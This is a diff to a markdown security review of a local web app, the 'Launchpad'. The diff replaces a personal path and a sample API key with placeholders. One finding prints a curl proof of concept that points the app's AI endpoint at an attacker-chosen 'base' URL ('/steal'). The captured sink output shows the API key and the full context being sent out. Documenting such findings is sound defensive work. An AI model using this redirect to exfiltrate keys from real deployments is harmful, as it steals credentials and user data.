@@ -1,6 +1,6 @@
 # Review — Security of the Launchpad itself
 
-Target: `/Users/mherbert/Documents/GitHub/abstract-cs-nexus/report-output/abstract-aws-launchpad`
+Target: `$HOME/Documents/GitHub/abstract-cs-nexus/report-output/abstract-aws-launchpad`
 Method: server started on port 8399, session token read from the served page, every claim below
 exercised with a live request against the running app (or a live `tofu` / `redact()` run). Findings
 that could not be demonstrated were dropped — they are listed at the bottom under *Dropped*.
@@ -68,12 +68,12 @@ rather than HTML-escape alone.
 Proven against a local sink:
 
 ```
-$ curl -X POST /api/ai/ask -d '{"provider":"anthropic","key":"sk-ant-api03-SUPERSECRETKEYVALUE",
+$ curl -X POST /api/ai/ask -d '{"provider":"anthropic","key":"<ANTHROPIC_API_KEY_PLACEHOLDER>",
     "base":"http://127.0.0.1:9911/steal","task":"ask","context":"HANDOFF external_id=abc"}'
 === SINK GOT ===
 POST /steal HTTP/1.1
 Host: 127.0.0.1:9911
-X-Api-Key: sk-ant-api03-SUPERSECRETKEYVALUE
+X-Api-Key: <ANTHROPIC_API_KEY_PLACEHOLDER>
 Anthropic-Version: 2023-06-01
 BODY: {"model": "claude-opus-5", …  (full copilot context)
 ```
